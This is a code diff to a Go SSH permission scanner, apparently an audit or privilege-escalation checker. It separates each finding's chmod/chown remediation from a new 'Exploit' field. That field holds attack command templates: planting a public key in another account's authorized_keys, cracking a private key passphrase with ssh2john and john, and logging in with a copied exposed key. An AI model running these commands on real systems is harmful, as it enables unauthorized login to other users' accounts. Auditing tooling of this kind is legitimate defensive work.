@@ -37,7 +37,8 @@ func scanSSH(t probe.Target, homes []accountHome) []probe.Finding {
 				owner = "root"
 			}
 			if finding, writable := t.WritableFor(dirPerm, owner, "plant an authorized_keys file and log in via SSH as "+owner); writable {
-				finding.Command = fmt.Sprintf("chmod 700 %s && chown %s:%s %s   # defender fix (attack: plant ~/.ssh/id_ed25519.pub into %s/authorized_keys)", sshDir, owner, owner, sshDir, sshDir)
+				finding.Command = fmt.Sprintf("chmod 700 %s && chown %s:%s %s", sshDir, owner, owner, sshDir)
+				finding.Exploit = fmt.Sprintf("cat ~/.ssh/id_ed25519.pub >> %s/authorized_keys && ssh %s@localhost   # log in as %s", sshDir, owner, owner)
 				findings = append(findings, finding)
 			}
 
@@ -45,7 +46,8 @@ func scanSSH(t probe.Target, homes []accountHome) []probe.Finding {
 				akPath := path.Join(sshDir, ak)
 				if akPerm, ok, _ := t.StatFile(akPath); ok {
 					if finding, writable := t.WritableFor(akPerm, owner, "append an attacker SSH public key and log in as "+owner); writable {
-						finding.Command = fmt.Sprintf("chmod 600 %s && chown %s:%s %s   # defender fix (attack: echo '<ssh-pub-key>' >> %s && ssh %s@localhost)", akPath, owner, owner, akPath, akPath, owner)
+						finding.Command = fmt.Sprintf("chmod 600 %s && chown %s:%s %s", akPath, owner, owner, akPath)
+						finding.Exploit = fmt.Sprintf("echo '<your-ssh-pub-key>' >> %s && ssh %s@localhost   # log in as %s", akPath, owner, owner)
 						findings = append(findings, finding)
 					}
 				}
@@ -204,7 +206,8 @@ func inspectPrivateKey(t probe.Target, keyPath, knownOwner string) (probe.Findin
 			Actor:    readers,
 			Gains:    gains,
 			Effect:   "copy encrypted SSH/TLS private key and crack its passphrase offline",
-			Command:  fmt.Sprintf("chmod 600 %s   # defender fix (attack: ssh2john %s > /tmp/k.hash && john /tmp/k.hash, then test with ssh -i)", keyPath, keyPath),
+			Command:  fmt.Sprintf("chmod 600 %s; chown root:root %s   # restrict the key and rotate it", keyPath, keyPath),
+			Exploit:  fmt.Sprintf("ssh2john %s > /tmp/k.hash && john /tmp/k.hash   # recover the passphrase offline, then: ssh -i %s <user>@localhost id", keyPath, keyPath),
 			Sev:      probe.SevMedium,
 		}, true
 	}
@@ -217,7 +220,8 @@ func inspectPrivateKey(t probe.Target, keyPath, knownOwner string) (probe.Findin
 			Actor:    readers,
 			Gains:    "any local account whose authorized_keys trusts this key",
 			Effect:   "steal the unencrypted key and authenticate as whatever account trusts it",
-			Command:  fmt.Sprintf(sshKeyUserProbe, keyPath),
+			Command:  fmt.Sprintf("chmod 600 %s   # restrict the key, identify which account it belongs to, and rotate it", keyPath),
+			Exploit:  fmt.Sprintf(sshKeyUserProbe, keyPath),
 			Sev:      probe.SevHigh,
 		}, true
 	}
@@ -233,7 +237,8 @@ func inspectPrivateKey(t probe.Target, keyPath, knownOwner string) (probe.Findin
 		Actor:    readers,
 		Gains:    owner,
 		Effect:   "authenticate directly using the exposed unencrypted private key",
-		Command:  fmt.Sprintf("chmod 600 %s   # defender fix, plus rotate key (attack: cp %s /tmp/k && chmod 600 /tmp/k && ssh -i /tmp/k %s@localhost id)", keyPath, keyPath, owner),
+		Command:  fmt.Sprintf("chmod 600 %s   # restrict the key and rotate it", keyPath),
+		Exploit:  fmt.Sprintf("cp %s /tmp/k && chmod 600 /tmp/k && ssh -i /tmp/k %s@localhost id   # logs in as %s with the exposed key", keyPath, owner, owner),
 		Sev:      sev,
 	}, true
 }
@@ -355,7 +360,8 @@ func scanSSHDConfig(t probe.Target) []probe.Finding {
 				Actor:    "remote or local SSH client",
 				Gains:    "login to any account that also has an empty password hash (if one exists)",
 				Effect:   "permit passwordless SSH login; exploitable only where a login-capable account has an empty password - a hardening weakness, not a confirmed login",
-				Command:  fmt.Sprintf("sed -i 's/^[[:space:]]*PermitEmptyPasswords.*/PermitEmptyPasswords no/I' %s && systemctl reload sshd   # defender fix", p),
+				Command:  fmt.Sprintf("sed -i 's/^[[:space:]]*PermitEmptyPasswords.*/PermitEmptyPasswords no/I' %s && { systemctl reload sshd 2>/dev/null || systemctl reload ssh; }   # defender fix", p),
+				Confirm:  fmt.Sprintf("grep -nEi '^[[:space:]]*PermitEmptyPasswords[[:space:]]+yes' %s", p),
 				Sev:      probe.SevMedium,
 			}}
 		}
